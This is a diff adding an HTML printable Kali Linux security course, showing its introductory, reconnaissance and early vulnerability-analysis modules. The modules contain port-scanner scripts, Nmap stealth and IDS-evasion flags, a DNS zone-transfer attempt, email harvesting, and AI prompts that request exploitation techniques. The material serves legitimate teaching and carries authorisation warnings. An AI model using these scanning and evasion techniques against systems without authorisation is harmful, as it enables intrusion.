@@ -1,0 +1,1358 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="light">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="description" content="Cybersecurity Skills Challenger: Kali Linux Edition — Complete printable course">
+<meta name="color-scheme" content="light">
+<title>🔐 CyberSkills Kali Linux — Complete Course (Printable)</title>
+<meta property="og:type" content="website">
+<meta property="og:title" content="🔐 CyberSkills Kali Linux — Complete Printable Course">
+<meta property="og:description" content="Complete printable version: all 9 modules, AI prompt library, CTF arena, and quiz answer keys in one document.">
+<meta property="og:site_name" content="CyberSkills Kali Linux">
+<meta property="og:locale" content="en_US">
+<meta property="og:url" content="https://advent06564.github.io/cyber-chop/print.html">
+<meta property="og:image" content="https://advent06564.github.io/cyber-chop/images/og-banner.svg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:type" content="image/svg+xml">
+<meta name="twitter:image" content="https://advent06564.github.io/cyber-chop/images/og-banner.svg">
+<meta property="og:image:alt" content="CyberSkills Kali Linux — cybersecurity course banner with shield and lock icon on dark background">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="🔐 CyberSkills Kali Linux — Complete Printable Course">
+<meta name="twitter:description" content="Print the entire cybersecurity course: 9 modules, 21 CTF challenges, 90 quiz answer keys. One click to PDF.">
+<meta name="robots" content="index, follow">
+<link rel="canonical" href="https://advent06564.github.io/cyber-chop/print.html">
+<link rel="stylesheet" href="css/style.css">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🔐</text></svg>">
+<style>
+/* === Print-specific overrides === */
+.print-bar {
+    position: fixed;
+    top: 0;
+    left: 0;
+    right: 0;
+    z-index: 1000;
+    background: var(--accent);
+    color: #fff;
+    padding: 12px 24px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    box-shadow: 0 2px 8px rgba(0,0,0,0.3);
+    font-family: var(--font-sans);
+    min-height: 56px;
+}
+.print-bar strong { color: #fff; font-size: 0.95rem; }
+.print-bar .print-btn {
+    background: #fff;
+    color: var(--accent);
+    border: none;
+    padding: 8px 20px;
+    border-radius: 6px;
+    font-weight: 700;
+    font-size: 0.9rem;
+    cursor: pointer;
+    transition: all var(--transition-fast);
+}
+.print-bar .print-btn:hover { background: #f0f0f0; transform: translateY(-1px); }
+body { padding-top: 56px; }
+body.no-print-bar { padding-top: 0; }
+
+/* === Cover / Title Page === */
+.cover-page { 
+    text-align: center; 
+    padding: 80px 40px 60px; 
+    max-width: 700px; 
+    margin: 0 auto;
+}
+.cover-page h1 {
+    font-size: 2.5rem;
+    background: linear-gradient(135deg, var(--accent), var(--orange));
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+    margin-bottom: 16px;
+}
+.cover-page .cover-subtitle {
+    font-size: 1.15rem;
+    color: var(--text-secondary);
+    margin-bottom: 32px;
+    font-weight: 500;
+}
+.cover-page .cover-meta {
+    font-size: 0.85rem;
+    color: var(--text-muted);
+    line-height: 2;
+}
+
+/* === Table of Contents === */
+.toc { max-width: 700px; margin: 0 auto 60px; }
+.toc h2 { border: none; margin-bottom: 24px; }
+.toc-list { list-style: none; padding: 0; }
+.toc-list li { 
+    padding: 6px 0; 
+    border-bottom: 1px dotted var(--border-color); 
+    display: flex; 
+    justify-content: space-between; 
+    align-items: center;
+    font-size: 0.9rem;
+}
+.toc-list li a { 
+    color: var(--text-primary); 
+    text-decoration: none;
+    font-weight: 500;
+}
+.toc-list li a:hover { color: var(--accent); text-decoration: underline; }
+.toc-list li .toc-badge { 
+    font-size: 0.7rem; 
+    padding: 2px 8px; 
+    border-radius: 10px; 
+    background: var(--bg-tertiary); 
+    color: var(--text-muted);
+}
+
+/* === Section/page breaks for print === */
+@media print {
+    .print-bar { display: none !important; }
+    body { padding-top: 0 !important; }
+    .no-print { display: none !important; }
+    
+    /* Cover page on page 1 */
+    .cover-page { page-break-after: always; }
+    
+    /* TOC on pages 2-3 */
+    .toc { page-break-after: always; }
+    
+    /* Each module starts new page */
+    .module-section { page-break-before: always; }
+    
+    /* Avoid breaking inside code blocks, tables, details */
+    pre, table, details, .callout { page-break-inside: avoid; }
+    h1, h2, h3, h4 { page-break-after: avoid; }
+    
+    /* Ensure details are open for printing */
+    details { display: block !important; }
+    details summary { pointer-events: none; }
+    details .details-content { display: block !important; }
+    
+    /* Hide back-to-top */
+    .back-to-top { display: none !important; }
+    
+    /* Expand content width */
+    .content-container { max-width: 100% !important; padding: 0 !important; }
+    
+    @page { margin: 1.8cm; size: A4; }
+    @page :first { margin-top: 2.5cm; }
+}
+
+/* === Section header module styling === */
+.module-section { margin-bottom: 40px; }
+.module-section .module-header { margin-bottom: 24px; }
+.module-section hr { margin: 28px 0; }
+
+/* TOC anchor offset for sticky bar */
+@media screen {
+    .module-section { scroll-margin-top: 70px; }
+    .cover-page { scroll-margin-top: 70px; }
+    .toc { scroll-margin-top: 70px; }
+}
+</style>
+</head>
+<body>
+
+<!-- Print-to-PDF top bar (hidden in print) -->
+<div class="print-bar no-print">
+    <strong>📄 Complete Course — Click "Print to PDF" to save as PDF</strong>
+    <button class="print-btn" onclick="window.print()">🖨️ Print to PDF</button>
+</div>
+
+<div class="main-content" role="main">
+<div class="content-container">
+
+<!-- ============================================================ -->
+<!-- COVER / TITLE PAGE -->
+<!-- ============================================================ -->
+<section class="cover-page" id="cover">
+    <h1>Cybersecurity Skills Challenger</h1>
+    <p class="cover-subtitle">Kali Linux Edition — Accelerated path from zero to cybersecurity practitioner <strong>powered by AI</strong></p>
+    <div class="cover-meta">
+        <strong>12 Sections · 9 Core Modules · 21 CTF Challenges · 90 Quiz Questions</strong><br>
+        Course Version 1.0 · June 2026<br>
+        Built with Codebuff · codebuff.com
+    </div>
+</section>
+
+<!-- ============================================================ -->
+<!-- TABLE OF CONTENTS -->
+<!-- ============================================================ -->
+<section class="toc" id="toc">
+    <h2>📋 Table of Contents</h2>
+    <ul class="toc-list">
+        <li><a href="#m01">Module 01: Foundations &amp; Pre-Requisites</a><span class="toc-badge">Beginner · 2-4 wks</span></li>
+        <li><a href="#m02">Module 02: Information Gathering &amp; Reconnaissance</a><span class="toc-badge">Beginner-Int · 2-3 wks</span></li>
+        <li><a href="#m03">Module 03: Vulnerability Analysis &amp; Scanning</a><span class="toc-badge">Intermediate · 2-3 wks</span></li>
+        <li><a href="#m04">Module 04: Web Application Security</a><span class="toc-badge">Intermediate · 3-4 wks</span></li>
+        <li><a href="#m05">Module 05: Exploitation &amp; Post-Exploitation</a><span class="toc-badge">Int-Adv · 3-4 wks</span></li>
+        <li><a href="#m06">Module 06: Password &amp; Wireless Attacks</a><span class="toc-badge">Intermediate · 2-3 wks</span></li>
+        <li><a href="#m07">Module 07: Network Defense, Forensics &amp; Reporting</a><span class="toc-badge">Intermediate · 3-4 wks</span></li>
+        <li><a href="#m08">Module 08: Soft Skills &amp; Career Development</a><span class="toc-badge">All Levels · Ongoing</span></li>
+        <li><a href="#m09">Module 09: Learning Paths by Budget</a><span class="toc-badge">Strategy · 15 min</span></li>
+        <li><a href="#ai">AI Prompt Library</a><span class="toc-badge">Reference · 30+ Prompts</span></li>
+        <li><a href="#ctf">CTF Challenge Arena</a><span class="toc-badge">21 Challenges</span></li>
+        <li><a href="#quiz">Assessment Quizzes — Answer Keys</a><span class="toc-badge">90 Questions</span></li>
+        <li><a href="#resources">Key Resources &amp; Legal Notice</a><span class="toc-badge">Reference</span></li>
+    </ul>
+</section>
+
+<!-- ============================================================ -->
+<!-- MODULE 01 -->
+<!-- ============================================================ -->
+<section class="module-section" id="m01">
+<div class="module-header"><h1>Module 01: Foundations & Pre-Requisites</h1><div class="module-meta"><span class="meta-tag meta-time">⏱️ 2-4 Weeks</span><span class="meta-tag meta-level">🎯 Absolute Beginner</span><span class="meta-tag meta-category">📦 Core</span></div></div>
+
+<h2>🧠 Part 1: Theory</h2>
+<h3>What Is Cybersecurity?</h3>
+<p>Cybersecurity protects systems, networks, and data from digital attacks. Think of it as a castle:</p>
+<ul><li><strong>Walls</strong> = Firewalls & Network Security</li><li><strong>Guards</strong> = Intrusion Detection Systems</li><li><strong>Locks</strong> = Authentication & Encryption</li><li><strong>Patrols</strong> = Monitoring & Incident Response</li></ul>
+
+<h4>The 3 Pillars (CIA Triad)</h4>
+<table><thead><tr><th>Pillar</th><th>Meaning</th><th>Example</th></tr></thead><tbody><tr><td><strong>Confidentiality</strong></td><td>Only authorized people can see data</td><td>Encryption, passwords</td></tr><tr><td><strong>Integrity</strong></td><td>Data hasn't been tampered with</td><td>Checksums, digital signatures</td></tr><tr><td><strong>Availability</strong></td><td>Systems are up when needed</td><td>Backups, DDoS protection</td></tr></tbody></table>
+
+<h3>Linux Essentials (Your New Home)</h3>
+<p>Kali Linux is built on Debian Linux. You MUST be comfortable with the terminal.</p>
+
+<h4>Pre-Requisite Skills</h4>
+<table><thead><tr><th>Skill</th><th>Why You Need It</th><th>Time to Learn</th></tr></thead><tbody><tr><td>Basic Linux commands</td><td>Everything in Kali runs via CLI</td><td>3-5 days</td></tr><tr><td>File permissions (<code>chmod</code>, <code>chown</code>)</td><td>Understanding system security</td><td>1-2 days</td></tr><tr><td>Process management (<code>ps</code>, <code>kill</code>, <code>top</code>)</td><td>Controlling tools & exploits</td><td>1 day</td></tr><tr><td>Package management (<code>apt</code>, <code>dpkg</code>)</td><td>Installing security tools</td><td>1 day</td></tr><tr><td>Basic bash scripting</td><td>Automating recon & attacks</td><td>3-5 days</td></tr><tr><td>Text processing (<code>grep</code>, <code>awk</code>, <code>sed</code>)</td><td>Parsing tool output</td><td>2-3 days</td></tr></tbody></table>
+
+<h4>Essential Linux Commands Cheat Sheet</h4>
+<div class="pre-header">bash</div>
+<pre><code># Navigation
+pwd                    # Where am I?
+ls -la                 # List all files with details
+cd /path               # Change directory
+find / -name "file"    # Search for files
+
+# File Operations
+cat file.txt           # View file contents
+head -n 20 file.txt    # First 20 lines
+tail -f log.txt        # Follow log in real-time
+grep "pattern" file    # Search inside files
+nano file.txt          # Edit file (beginner editor)
+
+# Permissions
+chmod +x script.sh     # Make executable
+chmod 600 secret.txt   # Owner read/write only
+sudo command           # Run as root (careful!)
+
+# Networking
+ifconfig               # Show network interfaces
+ip addr                # Modern network info
+ping google.com        # Test connectivity
+netstat -tulpn         # Show open ports
+ss -tulpn              # Modern alternative to netstat
+
+# Process Control
+ps aux                 # List all processes
+kill -9 PID            # Force kill a process
+htop                   # Pretty process viewer</code></pre>
+
+<h3>Networking Fundamentals</h3>
+<p>You can't hack what you don't understand. Networking is the backbone.</p>
+
+<h4>Must-Know Concepts: OSI & TCP/IP Models</h4>
+<table><thead><tr><th>OSI Model (7 Layers)</th><th>TCP/IP Model (4 Layers)</th></tr></thead><tbody><tr><td>7. Application</td><td rowspan="3">Application (HTTP, FTP, DNS, SSH)</td></tr><tr><td>6. Presentation</td></tr><tr><td>5. Session</td></tr><tr><td>4. Transport</td><td>Transport (TCP/UDP)</td></tr><tr><td>3. Network</td><td>Internet (IP, ICMP)</td></tr><tr><td>2. Data Link</td><td rowspan="2">Network Access (Ethernet, Wi-Fi)</td></tr><tr><td>1. Physical</td></tr></tbody></table>
+
+<h4>Key Networking Knowledge</h4>
+<table><thead><tr><th>Topic</th><th>Why It Matters</th></tr></thead><tbody><tr><td><strong>TCP vs UDP</strong></td><td>TCP is reliable (web, email); UDP is fast (streaming, gaming)</td></tr><tr><td><strong>Port Numbers</strong></td><td>22=SSH, 80=HTTP, 443=HTTPS, 445=SMB, 3389=RDP</td></tr><tr><td><strong>Subnetting & CIDR</strong></td><td>Understanding network ranges for scanning</td></tr><tr><td><strong>DNS</strong></td><td>Translates names→IPs; critical attack surface</td></tr><tr><td><strong>HTTP/HTTPS</strong></td><td>The web runs on this; essential for web app hacking</td></tr><tr><td><strong>ARP & MAC Addresses</strong></td><td>Local network communication</td></tr><tr><td><strong>DHCP</strong></td><td>How devices get IP addresses</td></tr></tbody></table>
+
+<h3>Scripting Basics</h3>
+<p>You need to automate. <strong>Python</strong> is the industry standard.</p>
+
+<h4>Python for Security (Minimal Viable Skills)</h4>
+<div class="pre-header">python</div>
+<pre><code># 1. Working with files
+with open('targets.txt', 'r') as f:
+    for line in f:
+        print(f"Scanning {line.strip()}...")
+
+# 2. Making HTTP requests
+import requests
+response = requests.get('http://target.com')
+print(response.headers)
+
+# 3. Running system commands
+import subprocess
+result = subprocess.run(['nmap', '-sV', '192.168.1.1'], 
+                       capture_output=True, text=True)
+print(result.stdout)
+
+# 4. Basic socket programming
+import socket
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect(('target.com', 80))
+s.send(b'GET / HTTP/1.0\r\n\r\n')
+print(s.recv(1024))
+
+# 5. Parsing JSON
+import json
+data = json.loads(response.text)
+for item in data['results']:
+    print(item['name'])</code></pre>
+
+<h4>Bash Scripting Essentials</h4>
+<div class="pre-header">bash</div>
+<pre><code>#!/bin/bash
+# Quick port scan script
+for port in {1..1024}; do
+    timeout 1 bash -c "echo >/dev/tcp/$1/$port" 2>/dev/null &&
+        echo "Port $port is OPEN"
+done</code></pre>
+
+<h3>Setting Up Your Lab</h3>
+<p><strong>Option A: Virtual Machine (Recommended for Beginners)</strong></p>
+<ol><li>Download <a href="https://www.virtualbox.org/">VirtualBox</a> — <strong>Free</strong></li><li>Download <a href="https://www.kali.org/get-kali/#kali-virtual-machines">Kali Linux VM</a> — <strong>Free</strong></li><li>Download <a href="https://sourceforge.net/projects/metasploitable/">Metasploitable 2</a> — <strong>Free</strong></li><li>Import both VMs into VirtualBox</li><li>Set both VMs to "Host-Only Network" so they can communicate</li><li>Boot up and verify: <code>ping &lt;metasploitable-ip&gt;</code></li></ol>
+<p><strong>Option B: Cloud Lab</strong> — AWS Free Tier (t2.micro, free 12 months) or Google Cloud ($300 credits)</p>
+<p><strong>Option C: Live USB</strong> — Write Kali ISO to USB with <a href="https://rufus.ie/">Rufus</a></p>
+
+<hr>
+<h2>🔨 Part 2: Practice</h2>
+<h3>Lab 1.1: Linux Survival</h3>
+<div class="pre-header">bash</div>
+<pre><code># EXERCISE 1: File System Navigation
+find /etc -name "*.conf" -mtime -7
+
+# EXERCISE 2: Process Investigation
+ps aux | grep "^root"
+
+# EXERCISE 3: Network Discovery
+sudo arp-scan --localnet
+
+# EXERCISE 4: Script Creation
+# Write a bash script that:
+# - Takes an IP as argument
+# - Pings it to check if alive
+# - Scans ports 21,22,80,443
+# - Saves results to a file</code></pre>
+
+<h3>Lab 1.2: Python Port Scanner</h3>
+<div class="pre-header">python</div>
+<pre><code>#!/usr/bin/env python3
+"""Simple TCP port scanner - your first security tool!"""
+import socket
+import sys
+
+def scan_port(host, port):
+    try:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.settimeout(1)
+        result = sock.connect_ex((host, port))
+        if result == 0:
+            print(f"[+] Port {port}/tcp is OPEN")
+        sock.close()
+    except:
+        pass
+
+if __name__ == "__main__":
+    host = sys.argv[1] if len(sys.argv) > 1 else "127.0.0.1"
+    print(f"Scanning {host}...")
+    for port in range(1, 1025):
+        scan_port(host, port)</code></pre>
+
+<hr>
+<h2>🤖 Part 3: AI Tools, Prompts & Shortcuts</h2>
+<h3>AI Prompt Templates for Beginners</h3>
+<details><summary>Prompt: Linux Command Explanation</summary><div class="details-content"><p><em>You are a Linux expert teaching a cybersecurity beginner. Explain what this command does, breaking down each part: [PASTE COMMAND]. Then explain when a penetration tester would use it.</em></p></div></details>
+<details><summary>Prompt: Networking Concept Clarifier</summary><div class="details-content"><p><em>Act as a cybersecurity instructor. Explain [CONCEPT, e.g., "TCP three-way handshake"] using a real-world analogy. Then explain how an attacker could exploit this process.</em></p></div></details>
+<details><summary>Prompt: Error Debugger</summary><div class="details-content"><p><em>I ran this command in Kali Linux and got this error: [PASTE COMMAND + ERROR]. Explain what went wrong in simple terms and how to fix it.</em></p></div></details>
+<details><summary>Prompt: Study Plan Generator</summary><div class="details-content"><p><em>Create a 2-week study plan for learning Linux basics focused on cybersecurity. I have [BEGINNER/INTERMEDIATE] experience. Include daily topics (30-60 min/day), hands-on exercises, and key commands to practice.</em></p></div></details>
+
+<h3>AI Tools for Module 01</h3>
+<table><thead><tr><th>Tool</th><th>Use For</th><th>Budget</th></tr></thead><tbody><tr><td><strong>ChatGPT / Claude</strong> (Free tier)</td><td>Explaining concepts, debugging errors</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>ShellGPT</strong> (<code>pip install shell-gpt</code>)</td><td>Generate shell commands from natural language</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>ExplainShell.com</strong></td><td>Breaks down any Linux command visually</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>GitHub Copilot</strong> (Free for students)</td><td>Write Python/Bash scripts faster</td><td><span class="badge-free">Free*</span></td></tr><tr><td><strong>Warp Terminal</strong> (Free)</td><td>AI-powered terminal with explanations</td><td><span class="badge-free">Free</span></td></tr></tbody></table>
+
+<h3>AI Shortcuts</h3>
+<div class="pre-header">bash</div>
+<pre><code># Use AI to generate commands from plain English
+sgpt "scan all open ports on 192.168.1.1 and save to file"
+# → AI generates: nmap -p- 192.168.1.1 -oN scan_results.txt
+
+# Use AI to explain complex man pages
+sgpt "explain what nmap -sS -sV -O -p- means"</code></pre>
+
+<h3>Speed Learning Tips</h3>
+<ol><li><strong>"Explain it to me like I'm 12"</strong> — Use this prompt suffix for any concept</li><li><strong>"What's the intuition behind..."</strong> — For understanding WHY, not just HOW</li><li><strong>"Generate 5 practice exercises for..."</strong> — Create your own labs</li><li><strong>"Compare X and Y in a table"</strong> — Fast comparison learning</li><li><strong>"Quiz me on..."</strong> — Active recall with AI</li></ol>
+
+<hr>
+<h2>📋 Module 01 Checklist</h2>
+<ul class="checklist"><li>Can navigate Linux filesystem confidently</li><li>Understand file permissions and can modify them</li><li>Can write a basic Python script</li><li>Can write a basic Bash script</li><li>Understand TCP/IP, ports, and the OSI model</li><li>Have Kali Linux running in a VM</li><li>Can ping your Metasploitable target</li><li>Have used AI to explain at least 5 new concepts</li><li>Completed the port scanner Python exercise</li></ul>
+
+<h2>📚 Free Resources</h2>
+<table><thead><tr><th>Resource</th><th>Link</th></tr></thead><tbody><tr><td>Kali Linux Revealed (Free Book)</td><td><a href="https://www.offsec.com/kali-training/">offsec.com/kali-training</a></td></tr><tr><td>Linux Journey (Interactive)</td><td><a href="https://linuxjourney.com/">linuxjourney.com</a></td></tr><tr><td>OverTheWire Bandit (Linux CTF)</td><td><a href="https://overthewire.org/wargames/bandit/">overthewire.org/wargames/bandit</a></td></tr><tr><td>Python for Everybody (Free Course)</td><td><a href="https://www.py4e.com/">py4e.com</a></td></tr><tr><td>SANS Cyber Aces (Free)</td><td><a href="https://www.cyberaces.org/">cyberaces.org</a></td></tr><tr><td>Professor Messer Network+ (Free Videos)</td><td><a href="https://www.youtube.com/@professormesser">YouTube</a></td></tr></tbody></table>
+
+<div class="callout callout-tip"><strong>💡 Pro Tip:</strong> Spend 70% of your time on PRACTICE, 20% on THEORY, and 10% learning AI tools. The terminal should be your second home.</div>
+</section>
+
+<!-- ============================================================ -->
+<!-- MODULE 02 -->
+<!-- ============================================================ -->
+<section class="module-section" id="m02">
+<div class="module-header"><h1>Module 02: Information Gathering & Reconnaissance</h1><div class="module-meta"><span class="meta-tag meta-time">⏱️ 2-3 Weeks</span><span class="meta-tag meta-level">🎯 Beginner-Intermediate</span><span class="meta-tag meta-category">📦 Information Gathering</span></div></div>
+
+<h2>🧠 Part 1: Theory</h2>
+<h3>The Art of Reconnaissance</h3>
+<p>Reconnaissance is the FIRST phase of any assessment. Before you break in, you watch the building.</p>
+
+<h4>The Two Types of Recon</h4>
+<table><thead><tr><th>Type</th><th>Description</th><th>Risk</th><th>Tools</th></tr></thead><tbody><tr><td><strong>Passive</strong></td><td>Gathering info WITHOUT touching the target</td><td>Zero</td><td>Google Dorking, WHOIS, Shodan, theHarvester</td></tr><tr><td><strong>Active</strong></td><td>Directly probing the target's systems</td><td>Medium-High</td><td>Nmap, dnsrecon, Nikto</td></tr></tbody></table>
+
+<h3>Passive Reconnaissance (OSINT)</h3>
+<h4>Key OSINT Data Points & Their Value</h4>
+<table><thead><tr><th>Data Point</th><th>Tool(s)</th><th>What It Tells You</th></tr></thead><tbody><tr><td><strong>WHOIS Records</strong></td><td><code>whois</code></td><td>Domain owner, registrar, creation date</td></tr><tr><td><strong>DNS Records</strong></td><td><code>dig</code>, <code>dnsrecon</code></td><td>A, MX, NS, TXT records; subdomains</td></tr><tr><td><strong>SSL Certificates</strong></td><td>crt.sh, <code>sslscan</code></td><td>Subdomains via certificate transparency</td></tr><tr><td><strong>Employee Info</strong></td><td><code>theHarvester</code>, LinkedIn</td><td>Email addresses, names for password guessing</td></tr><tr><td><strong>Tech Stack</strong></td><td><code>whatweb</code>, Wappalyzer</td><td>CMS, frameworks, server versions</td></tr><tr><td><strong>Exposed Services</strong></td><td>Shodan, Censys</td><td>Open ports, running services, IoT devices</td></tr><tr><td><strong>Historical Data</strong></td><td>Wayback Machine</td><td>Old site versions, deleted pages</td></tr></tbody></table>
+
+<h3>Active Reconnaissance — The Nmap Mastery Path</h3>
+<div class="pre-header">bash</div>
+<pre><code>Level 1: Host Discovery
+  nmap -sn 192.168.1.0/24          → Ping sweep: who's alive?
+
+Level 2: Port Scanning
+  nmap -p- target.com              → All 65535 ports
+  nmap -p 22,80,443 target.com     → Specific ports
+  nmap -F target.com               → Top 100 ports (fast)
+
+Level 3: Service Detection
+  nmap -sV target.com              → What's running on each port?
+  nmap -sV --version-intensity 9   → Aggressive version detection
+
+Level 4: OS Fingerprinting
+  nmap -O target.com               → Guess the operating system
+
+Level 5: NSE Scripts (The Real Power)
+  nmap --script vuln target.com    → Vulnerability scanning
+  nmap --script http-* target.com  → All HTTP-related scripts
+
+Level 6: Stealth Scanning
+  nmap -sS target.com              → SYN stealth (default, fast)
+  nmap -sN target.com              → NULL scan (bypass some firewalls)
+  nmap -f target.com               → Fragment packets (evade IDS)</code></pre>
+
+<h4>Nmap Timing Templates</h4>
+<div class="pre-header">text</div>
+<pre><code>-T0 (Paranoid)  → Extremely slow, IDS evasion
+-T1 (Sneaky)    → Slow, IDS evasion
+-T2 (Polite)    → Slower, less bandwidth
+-T3 (Normal)    → Default, balanced
+-T4 (Aggressive)→ Fast, assumes good network
+-T5 (Insane)    → Very fast, assumes excellent network</code></pre>
+
+<h3>Service Enumeration Deep Dive</h3>
+<div class="pre-header">bash</div>
+<pre><code># HTTP/HTTPS (80/443)
+whatweb target.com                          # Identify tech stack
+curl -I http://target.com                   # HTTP headers
+gobuster dir -u http://target.com -w wordlist.txt
+
+# SMB (445)
+enum4linux -a target.com                    # Full SMB enumeration
+smbclient -L //target.com                   # List shares
+nmap --script smb-* target.com              # All SMB NSE scripts
+
+# SSH (22)
+ssh-audit target.com                        # SSH configuration audit
+
+# FTP (21)
+nmap --script ftp-* target.com              # FTP anonymous check
+
+# DNS (53)
+dnsrecon -d target.com                      # DNS enumeration
+dig axfr @ns1.target.com target.com         # Zone transfer attempt</code></pre>
+
+<hr>
+<h2>🔨 Part 2: Practice</h2>
+<h3>Lab 2.1: OSINT Challenge</h3>
+<div class="pre-header">bash</div>
+<pre><code># Pick a bug bounty program (passive recon ONLY!)
+whois example.com
+dig example.com ANY
+curl -s "https://crt.sh/?q=%25.example.com&output=json" | jq .
+whatweb example.com
+theHarvester -d example.com -b google,linkedin</code></pre>
+
+<h3>Lab 2.2: Nmap Your Metasploitable</h3>
+<div class="pre-header">bash</div>
+<pre><code>TARGET="192.168.56.101"
+nmap -sn 192.168.56.0/24
+nmap -sS -p- $TARGET -oN portscan.txt
+nmap -sV -p $(grep "open" portscan.txt | cut -d'/' -f1 | tr '\n' ',') $TARGET
+nmap -sS -sV -O -A --script vuln $TARGET -oN fullscan.txt</code></pre>
+
+<h3>Lab 2.3: Write an Automated Recon Script</h3>
+<div class="pre-header">python</div>
+<pre><code>#!/usr/bin/env python3
+import subprocess, sys
+
+def run_command(cmd):
+    result = subprocess.run(cmd, shell=True, capture_output=True, text=True)
+    return result.stdout
+
+def recon(target):
+    print(f"\nRECON REPORT FOR: {target}")
+    print(f"\n--- WHOIS ---\n{run_command(f'whois {target}')[:500]}")
+    print(f"\n--- DNS ---\n{run_command(f'dig {target} ANY +short')}")
+    print(f"\n--- Nmap ---\n{run_command(f'nmap -F -sV {target}')}")
+    print(f"\n--- HTTP ---\n{run_command(f'curl -sI http://{target}')}")
+
+if __name__ == "__main__":
+    recon(sys.argv[1] if len(sys.argv)>1 else input("Target: "))</code></pre>
+
+<hr>
+<h2>🤖 Part 3: AI Tools, Prompts & Shortcuts</h2>
+<details><summary>Prompt: Nmap Output Interpreter</summary><div class="details-content"><p><em>You are a senior penetration tester. Analyze this Nmap output and explain: what each open service is, which are most likely vulnerable, and my next recon steps. [PASTE NMAP OUTPUT]</em></p></div></details>
+<details><summary>Prompt: OSINT Methodology Builder</summary><div class="details-content"><p><em>I need to perform OSINT on [TARGET COMPANY]. Create a step-by-step OSINT checklist including domain/subdomain discovery, employee email harvesting, technology stack identification, cloud storage discovery, social media analysis, and code repository leaks. For each step, give the exact tool and command.</em></p></div></details>
+<details><summary>Prompt: Service Enumeration Guide</summary><div class="details-content"><p><em>I found port [PORT] open running [SERVICE, e.g., "ProFTPD 1.3.5"]. List all ways to enumerate this service, known vulnerabilities, exploitation techniques, and Metasploit modules.</em></p></div></details>
+<details><summary>Prompt: Recon Script Generator</summary><div class="details-content"><p><em>Write a Python script that automates recon: Nmap top 1000 ports, service detection, HTTP directory brute-force, DNS enumeration, and saves output to ./recon/&lt;target&gt;/.</em></p></div></details>
+
+<h3>AI-Assisted Recon Tools</h3>
+<table><thead><tr><th>Tool</th><th>Description</th><th>Budget</th></tr></thead><tbody><tr><td><strong>Shodan</strong> (Free tier)</td><td>"Google for servers" — find exposed devices</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>Censys</strong> (Free tier)</td><td>Better certificate search than Shodan</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>theHarvester + AI</strong></td><td>Combine with AI to analyze harvested data</td><td><span class="badge-free">Free</span></td></tr><tr><td><strong>SpiderFoot</strong></td><td>Automated OSINT tool, AI to prioritize findings</td><td><span class="badge-free">Free</span></td></tr></tbody></table>
+
+<div class="callout callout-warn"><strong>⚠️ OPSEC Reminder:</strong> Passive recon = no direct contact = SAFE. Active recon = direct probing = ONLY on your lab or authorized targets. Bug bounty = READ THE RULES before scanning.</div>
+
+<h2>📋 Module 02 Checklist</h2>
+<ul class="checklist"><li>Can perform passive OSINT on a domain</li><li>Understand the difference between passive and active recon</li><li>Can do a full Nmap scan with service detection and NSE scripts</li><li>Can enumerate at least 3 different services (HTTP, SMB, FTP, etc.)</li><li>Have written a Python recon automation script</li><li>Used AI to analyze Nmap output at least 3 times</li><li>Performed OSINT on a real (bug bounty) target (passive only!)</li><li>Understand OPSEC: what leaves traces and what doesn't</li></ul>
+</section>
+
+<!-- ============================================================ -->
+<!-- MODULE 03 -->
+<!-- ============================================================ -->
+<section class="module-section" id="m03">
+<div class="module-header"><h1>Module 03: Vulnerability Analysis & Scanning</h1><div class="module-meta"><span class="meta-tag meta-time">⏱️ 2-3 Weeks</span><span class="meta-tag meta-level">🎯 Intermediate</span><span class="meta-tag meta-category">📦 Vulnerability Analysis</span></div></div>
+
+<h2>🧠 Part 1: Theory</h2>
+<p>Vulnerability analysis systematically identifies security weaknesses. Recon tells you WHAT exists. VA tells you WHAT'S WRONG with it.</p>
+
+<h3>CVE, CVSS, and the Vulnerability Ecosystem</h3>
+<table><thead><tr><th>Score Range</th><th>Severity</th><th>Action Priority</th></tr></thead><tbody><tr><td>9.0 - 10.0</td><td><strong>Critical</strong></td><td>Drop everything, patch NOW</td></tr><tr><td>7.0 - 8.9</td><td><strong>High</strong></td><td>Patch within days</td></tr><tr><td>4.0 - 6.9</td><td><strong>Medium</strong></td><td>Patch within weeks</td></tr><tr><td>0.1 - 3.9</td><td><strong>Low</strong></td><td>Patch when convenient</td></tr></tbody></table>
+
+<h3>Vulnerability Scanning Types</h3>
+<table><thead><tr><th>Scan Type</th><th>What It Does</th><th>Tool Example</th></tr></thead><tbody><tr><td><strong>Network Scan</strong></td><td>Finds open ports + service versions</td><td>Nmap, Nessus, OpenVAS</td></tr><tr><td><strong>Web App Scan</strong></td><td>Crawls and tests web applications</td><td>Nikto, OWASP ZAP, Burp Suite</td></tr><tr><td><strong>Database Scan</strong></td><td>Tests database configurations</td><td>sqlmap, SQLninja</td></tr><tr><td><strong>Configuration Scan</strong></td><td>Checks system hardening</td><td>Lynis, CIS-CAT</td></tr><tr><td><strong>Source Code Scan</strong></td><td>Analyzes code for flaws (SAST)</td><td>Bandit, SonarQube</td></tr></tbody></table>
+
+<h3>False Positives — The Critical Skill</h3>
+<blockquote><strong>"A vulnerability scanner that flags everything is useless. A scanner that misses things is dangerous."</strong></blockquote>
+<table><thead><tr><th>Type</th><th>Meaning</th><th>Consequence</th></tr></thead><tbody><tr><td><strong>True Positive</strong></td><td>Real vulnerability, correctly identified</td><td>✅ Good finding</td></tr><tr><td><strong>False Positive</strong></td><td>Scanner says vulnerable, but it's not</td><td>❌ Wastes time, ruins credibility</td></tr><tr><td><strong>False Negative</strong></td><td>Real vulnerability, scanner missed it</td><td>❌❌ Dangerous</td></tr></tbody></table>
+
+<h3>Key Kali Vulnerability Tools</h3>
